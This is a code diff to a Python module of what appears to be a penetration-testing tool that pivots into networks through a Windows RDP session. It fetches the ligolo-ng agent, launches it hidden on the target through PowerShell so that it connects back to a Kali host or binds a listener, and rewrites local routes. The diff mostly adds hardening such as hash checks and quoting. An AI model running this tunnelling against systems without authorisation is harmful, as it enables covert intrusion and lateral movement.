@@ -7,12 +7,13 @@ import subprocess
 import sys
 import time
 import urllib.request
+import uuid
 import zipfile
 from pathlib import Path
 
 from .agent import AgentClient
 from .rdprelay import RdpTcpRelay
-from .util import AGENT_EXE, PROJECT_DIR, ensure_dirs, parse_target, pid_alive, read_json, session_dir, tail, write_json_atomic
+from .util import AGENT_EXE, PROJECT_DIR, detect_kali_ip, ensure_dirs, parse_target, pid_alive, ps_quote, read_json, session_dir, tail, write_json_atomic
 
 AGENT_URL = (
     "https://github.com/nicocha30/ligolo-ng/releases/download/v0.9.2/"
@@ -45,27 +46,46 @@ def ensure_agent_exe(explicit=None):
     if AGENT_EXE.is_file() and AGENT_EXE.stat().st_size > 0:
         return AGENT_EXE
     AGENT_EXE.parent.mkdir(parents=True, exist_ok=True)
-    tmp_zip = PROJECT_DIR / "tools" / "agent-win.zip"
-    req = urllib.request.Request(AGENT_URL, headers={"User-Agent": "AirDP"})
-    with urllib.request.urlopen(req, timeout=60) as r:
-        data = r.read()
-    tmp_zip.write_bytes(data)
-    with zipfile.ZipFile(tmp_zip) as z:
-        for name in z.namelist():
-            if name.lower().endswith("agent.exe"):
-                with z.open(name) as src, open(AGENT_EXE, "wb") as dst:
-                    shutil.copyfileobj(src, dst)
+    tmp_zip = PROJECT_DIR / "tools" / f"agent-win-{uuid.uuid4().hex[:8]}.zip"
     try:
-        tmp_zip.unlink()
-    except Exception:
-        pass
-    if not AGENT_EXE.is_file() or AGENT_EXE.stat().st_size == 0:
-        raise RuntimeError("failed to fetch ligolo Windows agent")
-    return AGENT_EXE
+        req = urllib.request.Request(AGENT_URL, headers={"User-Agent": "AirDP"})
+        with urllib.request.urlopen(req, timeout=60) as r:
+            data = r.read()
+        if len(data) < 1024:
+            raise RuntimeError("agent archive too small")
+        expected = (os.environ.get("AIRDP_SHA256_AGENT_WIN_ZIP") or "").strip().lower()
+        if expected:
+            import hashlib
+
+            actual = hashlib.sha256(data).hexdigest()
+            if actual != expected:
+                raise RuntimeError(f"sha256 mismatch for agent archive: {actual} != {expected}")
+        tmp_zip.write_bytes(data)
+        extracted = False
+        with zipfile.ZipFile(tmp_zip) as z:
+            for name in z.namelist():
+                if name.lower().endswith("agent.exe"):
+                    with z.open(name) as src, open(AGENT_EXE, "wb") as dst:
+                        shutil.copyfileobj(src, dst)
+                    extracted = True
+        if not extracted or not AGENT_EXE.is_file() or AGENT_EXE.stat().st_size < 1024:
+            raise RuntimeError("failed to fetch ligolo Windows agent")
+        return AGENT_EXE
+    finally:
+        try:
+            tmp_zip.unlink()
+        except Exception:
+            pass
 
 
 def _copy_agent_to_share(target, explicit=None):
     src = ensure_agent_exe(explicit)
+    try:
+        from . import security
+
+        security.verify_tool(src)
+    except Exception:
+        raise
     d, share = ensure_dirs(target)
     dst = share / "tools" / "agent.exe"
     if not dst.exists() or dst.stat().st_size != src.stat().st_size:
@@ -82,6 +102,12 @@ def ensure_relay_exe():
 
 def _copy_relay_to_share(target):
     src = ensure_relay_exe()
+    try:
+        from . import security
+
+        security.verify_tool(src)
+    except Exception:
+        raise
     d, share = ensure_dirs(target)
     dst = share / "tools" / "airdp-relay.exe"
     if not dst.exists() or dst.stat().st_size != src.stat().st_size:
@@ -95,9 +121,19 @@ def probe_reverse(target, kali_ip, timeout_ms=3000):
     client = AgentClient(target)
     if not client.alive(max_age=10.0):
         return False
-    srv = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+    family = socket.AF_INET6 if ":" in str(kali_ip) else socket.AF_INET
+    srv = socket.socket(family, socket.SOCK_STREAM)
     srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-    srv.bind(("0.0.0.0", 0))
+    try:
+        srv.bind((kali_ip, 0))
+    except OSError:
+        try:
+            srv.close()
+        except Exception:
+            pass
+        srv = socket.socket(family, socket.SOCK_STREAM)
+        srv.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
+        srv.bind(("::" if family == socket.AF_INET6 else "0.0.0.0", 0))
     srv.listen(1)
     srv.settimeout(0.2)
     port = srv.getsockname()[1]
@@ -120,8 +156,8 @@ def probe_reverse(target, kali_ip, timeout_ms=3000):
     t.start()
     ps = (
         "try { $c = New-Object System.Net.Sockets.TcpClient; "
-        f"$ar = $c.BeginConnect('{kali_ip}', {port}, $null, $null); "
-        f"if ($ar.AsyncWaitHandle.WaitOne({timeout_ms})) {{ $c.EndConnect($ar); $c.Close(); Write-Output 'AIRDP_OK' }} "
+        f"$ar = $c.BeginConnect({ps_quote(kali_ip)}, {int(port)}, $null, $null); "
+        f"if ($ar.AsyncWaitHandle.WaitOne({int(timeout_ms)})) {{ $c.EndConnect($ar); $c.Close(); Write-Output 'AIRDP_OK' }} "
         "else { $c.Close(); Write-Output 'AIRDP_FAIL' } } "
         "catch { Write-Output 'AIRDP_FAIL' }"
     )
@@ -149,21 +185,6 @@ def _sudo_passwordless():
         start_new_session=True,
     )
     return r.returncode == 0
-
-
-def detect_kali_ip(target):
-    env = os.environ.get("AIRDP_KALI_IP")
-    if env:
-        return env
-    info = parse_target(target)
-    try:
-        s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
-        s.connect((info["host"], info["port"]))
-        ip = s.getsockname()[0]
-        s.close()
-        return ip
-    except Exception:
-        return "127.0.0.1"
 
 
 def pivot_paths(target):
@@ -197,7 +218,7 @@ def _write_ligolo_config(ligdir):
         "web:\n"
         "    enabled: false\n"
     )
-    cfg.write_text(text)
+    cfg.write_text(text, encoding="utf-8")
     return cfg
 
 
@@ -313,6 +334,67 @@ class PivotDaemon:
     def reset_segment(self):
         self.segment = ""
 
+    def _routes_backup_path(self):
+        return self.paths["dir"] / "routes_backup.json"
+
+    def _capture_routes(self):
+        routes = {}
+        try:
+            rr = subprocess.run(["ip", "-o", "route", "show"], capture_output=True, text=True)
+            for line in rr.stdout.splitlines():
+                toks = line.split()
+                if len(toks) < 3 or "dev" not in toks:
+                    continue
+                try:
+                    dev = toks[toks.index("dev") + 1]
+                except Exception:
+                    continue
+                if dev == self.interface:
+                    continue
+                routes[toks[0]] = toks
+        except Exception:
+            routes = {}
+        try:
+            write_json_atomic(
+                self._routes_backup_path(),
+                {"interface": self.interface, "routes": routes, "updated": time.time()},
+                mode=0o600,
+            )
+        except Exception:
+            pass
+        return routes
+
+    def _restore_routes(self):
+        data = read_json(self._routes_backup_path(), {}) or {}
+        routes = data.get("routes") or {}
+        if not isinstance(routes, dict):
+            return
+        current = {}
+        try:
+            rr = subprocess.run(["ip", "-o", "route", "show"], capture_output=True, text=True)
+            for line in rr.stdout.splitlines():
+                toks = line.split()
+                if len(toks) >= 3:
+                    current[toks[0]] = toks
+        except Exception:
+            current = {}
+        for cidr, toks in routes.items():
+            if not isinstance(toks, list) or not toks:
+                continue
+            cur = current.get(str(cidr))
+            if cur is not None:
+                try:
+                    dev = cur[cur.index("dev") + 1] if "dev" in cur else ""
+                except Exception:
+                    dev = ""
+                if dev != self.interface:
+                    self.log(f"route {cidr} modifiée hors tunnel, non restaurée")
+                    continue
+            try:
+                self._privileged(["ip", "route", "replace"] + [str(x) for x in toks])
+            except Exception:
+                pass
+
     def _privileged(self, argv):
         if os.geteuid() == 0:
             return subprocess.run(argv, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
@@ -337,15 +419,59 @@ class PivotDaemon:
                 return
             self.sudo_pw = line.rstrip("\n")
         self.log(f"pivot daemon start target={self.target} iface={self.interface} laddr={self.laddr}")
+        attempts = 0
         try:
-            self._run()
-        except Exception as e:
-            self.error = str(e)
-            try:
-                self.setstate("failed", error=self.error)
-            except Exception:
-                pass
-            self.log(f"failed: {e}")
+            max_retries = int(os.environ.get("AIRDP_PIVOT_RECONNECT_RETRIES", "3") or 3)
+        except Exception:
+            max_retries = 3
+        try:
+            while not self.stop_flag:
+                try:
+                    self._run()
+                    break
+                except Exception as e:
+                    self.error = str(e)
+                    self.log(f"pivot error: {e}")
+                    if self.stop_flag or self.paths["stop"].exists() or attempts >= max(0, max_retries):
+                        try:
+                            self.setstate("failed", error=self.error)
+                        except Exception:
+                            pass
+                        break
+                    attempts += 1
+                    try:
+                        from . import metrics
+
+                        metrics.inc("pivot.reconnect")
+                    except Exception:
+                        pass
+                    self.log(f"tentative de reconnexion ligolo {attempts}/{max_retries}")
+                    try:
+                        if self.relay is not None:
+                            self.relay.stop()
+                            self.relay = None
+                    except Exception:
+                        pass
+                    if self.p is not None:
+                        try:
+                            self.p.close(force=True)
+                        except Exception:
+                            pass
+                        self.p = None
+                    self.buf = ""
+                    self.segment = ""
+                    self.eof = False
+                    try:
+                        c = AgentClient(self.target)
+                        if c.alive(max_age=5.0):
+                            c.exec(
+                                "Get-Process -Name airdp-agent,airdp-relay -ErrorAction SilentlyContinue "
+                                "| Stop-Process -Force -ErrorAction SilentlyContinue",
+                                timeout=5.0,
+                            )
+                    except Exception:
+                        pass
+                    time.sleep(min(10.0, 2.0 * attempts))
         finally:
             self.cleanup()
 
@@ -465,11 +591,11 @@ class PivotDaemon:
         if self.mode == "reverse":
             connect = f"{self.kali_ip}:{self.proxy_port}"
             ps_cmd = kill_helpers + copy_agent + (
-                f"Start-Process -FilePath $dst -ArgumentList @('-connect','{connect}','-ignore-cert','-retry') -WindowStyle Hidden"
+                "Start-Process -FilePath $dst -ArgumentList @('-connect'," + ps_quote(connect) + ",'-ignore-cert','-retry') -WindowStyle Hidden"
             )
         elif self.mode == "bind":
             ps_cmd = kill_helpers + copy_agent + (
-                f"Start-Process -FilePath $dst -ArgumentList @('-bind','0.0.0.0:{self.bind_port}','-ignore-cert') -WindowStyle Hidden"
+                "Start-Process -FilePath $dst -ArgumentList @('-bind'," + ps_quote(f"0.0.0.0:{int(self.bind_port)}") + ",'-ignore-cert') -WindowStyle Hidden"
             )
         elif self.mode == "rdp":
             if self.relay is None:
@@ -481,7 +607,7 @@ class PivotDaemon:
                 "$relay = Join-Path $env:TEMP 'airdp-relay.exe'; "
                 "$needR = $true; if (Test-Path -LiteralPath $relay) { try { if ((Get-Item -LiteralPath $relay).Length -eq " + str(relay_sz) + ") { $needR = $false } } catch {} }; "
                 "if ($needR) { Copy-Item -LiteralPath '\\\\tsclient\\airdp\\tools\\airdp-relay.exe' -Destination $relay -Force }; "
-                f"Start-Process -FilePath $relay -ArgumentList @('-listen','127.0.0.1:{self.bind_port}','-share','\\\\tsclient\\airdp\\rt','-window','64','-chunk','32768') -WindowStyle Hidden; "
+                f"Start-Process -FilePath $relay -ArgumentList @('-listen','127.0.0.1:{self.bind_port}','-share','\\\\tsclient\\airdp\\rt','-segment','1048576','-max-segments','16','-chunk','32768') -WindowStyle Hidden; "
                 "Start-Sleep -Milliseconds 200; "
             ) + copy_agent + (
                 f"Start-Process -FilePath $dst -ArgumentList @('-connect','127.0.0.1:{self.bind_port}','-ignore-cert','-retry') -WindowStyle Hidden"
@@ -508,7 +634,7 @@ class PivotDaemon:
         if self.mode == "bind":
             time.sleep(1.0)
             target_host = parse_target(self.target)["host"]
-            self.p.sendline(f"connect_agent --ip {target_host}:{self.bind_port} --ignore-cert")
+            self.p.sendline(f"connect_agent --ip {target_host}:{int(self.bind_port)} --ignore-cert")
             if not self.pump(r"Agent connected[^\n]*|error[^\n]*", timeout=self.agent_timeout):
                 raise RuntimeError(
                     f"bind agent did not connect on {target_host}:{self.bind_port}; check Windows firewall for inbound TCP/{self.bind_port}"
@@ -535,15 +661,7 @@ class PivotDaemon:
         if not self.pump(r"Agent : .*?» ", timeout=10):
             raise RuntimeError("session selection failed: " + self.segment[-300:])
 
-        existing_routes = {}
-        try:
-            rr = subprocess.run(["ip", "-o", "route", "show"], capture_output=True, text=True)
-            for line in rr.stdout.splitlines():
-                toks = line.split()
-                if len(toks) >= 3 and "airdp" not in toks:
-                    existing_routes[toks[0]] = toks
-        except Exception:
-            existing_routes = {}
+        existing_routes = self._capture_routes()
 
         self.reset_segment()
         self.p.sendline(f"autoroute --interface {self.interface}")
@@ -635,7 +753,7 @@ class PivotDaemon:
         try:
             if self.mode == "rdp":
                 try:
-                    (session_dir(self.target) / "share" / "rt" / "stop").write_text("stop")
+                    (session_dir(self.target) / "share" / "rt" / "stop").write_text("stop", encoding="utf-8")
                 except Exception:
                     pass
             try:
@@ -668,6 +786,11 @@ class PivotDaemon:
                 self._privileged(["ip", "link", "del", self.interface])
             except Exception:
                 pass
+            try:
+                self._restore_routes()
+                self.log("routes sauvegardées restaurées")
+            except Exception:
+                pass
             if self.status not in ("failed", "stopped"):
                 self.setstate("stopped")
             elif self.status == "failed":
@@ -692,7 +815,9 @@ def pivot_up(target, interface="airdp", port=11601, laddr=None, kali_ip=None, ag
     if not client.alive(max_age=10.0):
         raise RuntimeError("Windows RDP agent is not responding; run 'airdp up' / 'airdp connect' first")
     if laddr is not None:
-        lhost, _, lport = laddr.rsplit(":", 1)[0], "", laddr.rsplit(":", 1)[-1]
+        parts = laddr.rsplit(":", 1)
+        lhost = parts[0]
+        lport = parts[1] if len(parts) == 2 else ""
         if lport.isdigit():
             port = int(lport)
         laddr = f"{lhost}:{port}"
@@ -805,6 +930,7 @@ def pivot_up(target, interface="airdp", port=11601, laddr=None, kali_ip=None, ag
     write_json_atomic(p["state"], init_state)
 
     def finish_or_fallback(reason):
+        global _SUDO_PW_CACHE
         if requested_mode == "auto" and mode == "reverse" and not _fallback:
             print(f"[!] {reason}; bascule automatique sur le tunnel RDP...", flush=True)
             try:
@@ -825,6 +951,7 @@ def pivot_up(target, interface="airdp", port=11601, laddr=None, kali_ip=None, ag
                 bind_port=bind_port,
                 _fallback=True,
             )
+        _SUDO_PW_CACHE = None
         raise RuntimeError(reason)
 
     deadline = time.time() + proxy_timeout
@@ -836,6 +963,7 @@ def pivot_up(target, interface="airdp", port=11601, laddr=None, kali_ip=None, ag
             last = status
             print(f"[*] pivot: {status}" + (f" ({st.get('error')})" if st.get("error") else ""), flush=True)
         if status == "ready":
+            _SUDO_PW_CACHE = None
             print(f"[+] pivot ready: interface={interface} tunnel via {kali_ip}:{port} mode={mode}")
             return st
         if status == "failed":
@@ -860,7 +988,7 @@ def send_proxy_command(target, command, timeout=10.0):
         out_file.unlink()
     except Exception:
         pass
-    cmd_file.write_text(command)
+    cmd_file.write_text(command, encoding="utf-8")
     deadline = time.time() + timeout
     while time.time() < deadline:
         if out_file.exists():
@@ -893,7 +1021,7 @@ def pivot_down(target):
             pass
         return False
     try:
-        p["stop"].write_text("stop")
+        p["stop"].write_text("stop", encoding="utf-8")
     except Exception:
         pass
     for _ in range(40):
@@ -903,6 +1031,15 @@ def pivot_down(target):
     if pid_alive(pid):
         try:
             os.kill(int(pid), 15)
+        except Exception:
+            pass
+        for _ in range(10):
+            if not pid_alive(pid):
+                break
+            time.sleep(0.1)
+    if pid_alive(pid):
+        try:
+            os.kill(int(pid), 9)
         except Exception:
             pass
     return True
